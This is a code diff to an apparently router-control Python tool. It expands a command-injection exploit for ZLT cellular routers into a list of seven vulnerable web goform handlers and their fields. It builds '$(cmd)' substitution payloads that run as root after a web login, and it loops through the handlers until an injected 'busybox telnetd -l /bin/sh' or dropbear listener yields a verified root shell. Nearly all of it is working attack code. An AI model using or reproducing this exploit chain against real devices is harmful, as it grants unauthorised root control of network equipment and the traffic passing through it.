@@ -195,36 +195,92 @@ def reboot(client: ZltClient) -> Dict:
     return client.post("REBOOT_DEVICE")
 
 
-INJECT_GOFORM = "REMOVE_WHITE_SITE"
+# -- injection vectors ------------------------------------------------------
+# Each entry is a web goform whose handler pastes one field straight into a
+# shell command, so a value of $(cmd) runs as root with nothing but a web login.
+# The list was read out of the unit's own service.js (see
+# specs/webui/goforms-from-service-js.json), not guessed.
+#
+# REMOVE_WHITE_SITE is measured live and stays first: its write is a delete of
+# an id that cannot exist, so it changes nothing. The rest are fallbacks for a
+# build that drops a handler while keeping the others, and they DO write config
+# (a whitelist row, a client hostname, a USSD attempt), which `changes` states
+# so nothing surprising is left behind. A vector is never assumed to work: the
+# shell it starts is what proves it, and the caller may name one to force it.
+INJECT_VECTORS = [
+    {"goform": "REMOVE_WHITE_SITE", "field": "ids", "prefix": "1 ",
+     "template": "$(%s)", "extra": (),
+     "changes": "nothing: the id cannot exist"},
+    {"goform": "GOFORM_HTTPSHARE_CHECK_FILE", "field": "path_SD_CARD",
+     "prefix": "", "template": "$(%s)", "extra": (),
+     "changes": "nothing: the handler only tests a path"},
+    {"goform": "EDIT_HOSTNAME", "field": "hostname", "prefix": "",
+     "template": "$(%s)", "extra": (("mac", "00:00:00:00:00:00"),),
+     "changes": "hostname of a mac that is not on the lan"},
+    {"goform": "DEL_DEVICE", "field": "hostname", "prefix": "",
+     "template": "$(%s)", "extra": (("mac", "00:00:00:00:00:00"),),
+     "changes": "nothing: no such client"},
+    {"goform": "ADD_WHITE_SITE", "field": "site", "prefix": "",
+     "template": "$(%s)", "extra": (("name", "bootstrap"),),
+     "changes": "one whitelist row named bootstrap"},
+    {"goform": "ADD_WHITE_SITE", "field": "name", "prefix": "",
+     "template": "$(%s)", "extra": (("site", "example.invalid"),),
+     "changes": "one whitelist row named after the command"},
+    {"goform": "USSD_PROCESS", "field": "USSD_send_number", "prefix": "",
+     "template": "$(%s)", "extra": (("USSD_operator", ""),
+                                     ("notCallback", "1")),
+     "changes": "one ussd attempt on the network"},
+]
+
+# Kept for callers that only want the primary channel's name.
+INJECT_GOFORM = INJECT_VECTORS[0]["goform"]
 
 
-def inject_cmd(client: ZltClient, cmd: str) -> Dict:
-    """Run one shell command as root through goformId=REMOVE_WHITE_SITE.
-
-    The whitelist-delete handler pastes its ``ids`` field into a shell command,
-    so ``ids="1 $(cmd)"`` executes cmd as root. It needs a web login but no
-    prior shell, which makes it the only exec lever on a build that ships no
-    daemon of its own (see SPEC "box2 dropbear").
-    """
-    if not cmd or not cmd.strip():
-        raise ValueError("no command given")
-    return client.post(INJECT_GOFORM, ids="1 $(%s)" % cmd.strip())
+def vector_by_name(name: str) -> Dict:
+    """The named vector, or the primary one when no name is given."""
+    for vec in INJECT_VECTORS:
+        if name and vec["goform"] == name:
+            return vec
+    if name:
+        raise ValueError("unknown injection vector: %s" % name)
+    return INJECT_VECTORS[0]
 
 
-def inject_steps(client: ZltClient, cmds) -> Dict:
-    """Run several commands as ONE injected value, in order.
+def _vector_payload(vec: Dict, cmds) -> str:
+    """The field value that carries every command, in order.
 
-    The handler does not pass shell operators through: a `;` or `&&` chain is
+    The handlers do not pass shell operators through: a `;` or `&&` chain is
     accepted with result success and then silently does nothing. Consecutive
     command substitutions are what works, since each one is still a simple
-    command, so this is how a multi-step sequence lands in one POST (which is
-    all a unit that reboots after every injection allows).
+    command, so this is how a multi-step sequence lands in ONE post (all a unit
+    that resets after an injection allows).
     """
     parts = [c.strip() for c in cmds if c and c.strip()]
     if not parts:
         raise ValueError("no commands given")
-    return client.post(INJECT_GOFORM,
-                       ids="1 " + "".join("$(%s)" % c for c in parts))
+    return vec.get("prefix", "") + "".join(vec["template"] % c for c in parts)
+
+
+def inject_cmd(client: ZltClient, cmd: str, vector: Optional[Dict] = None) -> Dict:
+    """Run one shell command as root through an injection vector.
+
+    Defaults to the measured primary channel (REMOVE_WHITE_SITE); pass another
+    entry of INJECT_VECTORS when the primary handler is absent on the build.
+    """
+    if not cmd or not cmd.strip():
+        raise ValueError("no command given")
+    return _inject(client, [cmd], vector or INJECT_VECTORS[0])
+
+
+def inject_steps(client: ZltClient, cmds, vector: Optional[Dict] = None) -> Dict:
+    """Run several commands as ONE injected value, in order (see payload)."""
+    return _inject(client, cmds, vector or INJECT_VECTORS[0])
+
+
+def _inject(client: ZltClient, cmds, vec: Dict) -> Dict:
+    fields = dict(vec.get("extra") or ())
+    fields[vec["field"]] = _vector_payload(vec, cmds)
+    return client.post(vec["goform"], **fields)
 
 
 def _verify_shell(host: str, port: int, transport: str, *, password: str = "",
@@ -257,7 +313,8 @@ def _verify_shell(host: str, port: int, transport: str, *, password: str = "",
 def bootstrap_shell(client: ZltClient, host: str, *, busybox_url: str = "",
                     port: int = TELNET_PORT, ssh_port: int = SSH_PORT,
                     password: str = "", source_ip: Optional[str] = None,
-                    wait: float = 25.0) -> Dict:
+                    wait: float = 25.0, per_vector_wait: float = 0.0,
+                    vectors=None) -> Dict:
     """Start a root shell through the injection, in ONE injected command.
 
     The ladder has to be single-shot: on the DEMO build every injected command
@@ -273,11 +330,13 @@ def bootstrap_shell(client: ZltClient, host: str, *, busybox_url: str = "",
     Nothing outside volatile /tmp is written and no nv key is touched, so a
     reset leaves the unit behaving exactly as before.
 
-    Returns {"ok", "steps", "telnet_open", "ssh_open", "transport", "error"},
-    where `transport` is set only after a real command ran over it.
+    Returns {"ok", "steps", "attempts", "vector", "telnet_open", "ssh_open",
+    "transport", "error"}, where `transport` is set only after a real command ran
+    over it and `vector` names the goform that produced it.
     """
-    out = {"ok": False, "steps": [], "telnet_open": False, "ssh_open": False,
-           "transport": None, "error": ""}
+    out = {"ok": False, "steps": [], "attempts": [], "vector": None,
+           "telnet_open": False, "ssh_open": False, "transport": None,
+           "error": ""}
 
     def claim(tr: str) -> Dict:
         out[("ssh_open" if tr == "ssh" else "telnet_open")] = True
@@ -306,32 +365,64 @@ def bootstrap_shell(client: ZltClient, host: str, *, busybox_url: str = "",
     steps += ["busybox telnetd -l /bin/sh -p %d" % port,
               "/usr/sbin/dropbear -p %d -r /etc/dropbear/dropbear_rsa_host_key"
               " -r /etc/dropbear/dropbear_dss_host_key" % ssh_port]
-    try:
-        inject_steps(client, steps)
-        out["steps"].append("single-shot")
-    except Exception as e:  # noqa: BLE001
-        # The handler drops the connection right after running the command, so
-        # a reset here means the command went out; keep polling either way.
-        out["steps"].append("single-shot-reset")
-        out["error"] = "injection replied with %s" % type(e).__name__
+    # 2. Walk the vector list: a build can ship one injectable handler and drop
+    #    another, so the channel itself has to be discovered rather than assumed.
+    #    Each attempt is followed by the same poll, because the shell coming up is
+    #    the only proof that a handler executes.
+    vecs = list(vectors or INJECT_VECTORS)
+    for i, vec in enumerate(vecs):
+        if i:
+            # A previous attempt may have reset and rebooted the unit; a post
+            # sent while it is booting is lost, so wait for the web port first.
+            out["steps"].append("waiting-for-web")
+            _wait_http(host, source_ip=source_ip, timeout=90.0)
+        attempt = {"goform": vec["goform"], "field": vec["field"],
+                   "changes": vec.get("changes", ""), "result": ""}
+        out["attempts"].append(attempt)
+        try:
+            inject_steps(client, steps, vector=vec)
+            attempt["result"] = "sent"
+            out["steps"].append("single-shot:%s" % vec["goform"])
+        except Exception as e:  # noqa: BLE001
+            # The handler drops the connection right after running the command,
+            # so a reset here means the command went out; keep polling either way.
+            attempt["result"] = type(e).__name__
+            out["steps"].append("single-shot-reset:%s" % vec["goform"])
+            out["error"] = "injection replied with %s" % type(e).__name__
 
-    # 2. Wait for a listener, then prove it with a command before claiming it.
-    end = time.time() + wait
-    while time.time() < end:
-        for tr, p in (("telnet", port), ("ssh", ssh_port)):
-            if not out[("ssh_open" if tr == "ssh" else "telnet_open")] \
-                    and probe_port(host, p, timeout=1.0, source_ip=source_ip):
-                sh = _verify_shell(host, p, tr, password=password, source_ip=source_ip)
-                if sh is not None:
-                    sh.close()
-                    out["error"] = ""
-                    out["steps"].append("verified-%s" % tr)
-                    return claim(tr)
-        time.sleep(1.0)
+        # 3. Wait for a listener, then prove it with a command before claiming it.
+        end = time.time() + (per_vector_wait or wait)
+        while time.time() < end:
+            for tr, p in (("telnet", port), ("ssh", ssh_port)):
+                if not out[("ssh_open" if tr == "ssh" else "telnet_open")] \
+                        and probe_port(host, p, timeout=1.0, source_ip=source_ip):
+                    sh = _verify_shell(host, p, tr, password=password,
+                                       source_ip=source_ip)
+                    if sh is not None:
+                        sh.close()
+                        out["error"] = ""
+                        out["steps"].append("verified-%s" % tr)
+                        attempt["result"] = "verified"
+                        out["vector"] = vec["goform"]
+                        return claim(tr)
+            time.sleep(1.0)
 
+    tried = ", ".join(v["goform"] for v in vecs)
     out["error"] = out["error"] or (
-        "no usable shell on telnet %d / ssh %d after injection" % (port, ssh_port))
+        "no usable shell on telnet %d / ssh %d after trying %s"
+        % (port, ssh_port, tried))
     return out
+
+
+def _wait_http(host: str, *, source_ip: Optional[str] = None,
+               timeout: float = 90.0) -> bool:
+    """Wait for the unit's web port, so a post is not sent into its boot."""
+    end = time.time() + timeout
+    while time.time() < end:
+        if probe_port(host, 80, timeout=1.0, source_ip=source_ip):
+            return True
+        time.sleep(2.0)
+    return False
 
 
 def inject_at(client: ZltClient, at_command: str) -> Dict:
